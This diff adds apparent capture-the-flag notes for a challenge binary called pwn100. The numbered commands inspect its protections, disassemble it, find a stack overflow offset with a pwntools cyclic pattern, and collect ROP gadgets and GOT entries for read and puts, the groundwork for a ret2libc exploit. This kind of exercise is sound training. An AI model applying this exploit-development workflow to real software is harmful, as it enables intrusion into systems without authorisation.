@@ -1,0 +1,33 @@
+1、
+chmod +x pwn100
+file pwn100
+pwn checksec ./pwn100
+2、
+readelf -h pwn100 | grep Entry
+3、
+gdb -q -batch -ex "x/20i 0x400550" ./pwn100
+4、
+gdb -q -batch -ex "x/20i 0x4006b8" ./pwn100
+5、
+gdb -q -batch -ex "x/20i 0x40068e" ./pwn100
+5、
+gdb -q -batch -ex "x/20i 0x40063d" ./pwn100
+
+objdump -d -j .plt ./pwn100
+6、
+python3 -c "
+from pwn import *
+context.arch='amd64'
+context.log_level='error'
+p = process('./pwn100')
+p.send(cyclic(200))
+p.wait()
+core = p.corefile
+print('offset =', cyclic_find(core.fault_addr))
+#print('offset =', cyclic_find(core.rip))
+"
+7、
+ROPgadget --binary ./pwn100 --only "pop|ret" | grep -E "rdi|: ret$"
+8、
+objdump -R ./pwn100 | grep -E "read|puts|libc_start_main"
+
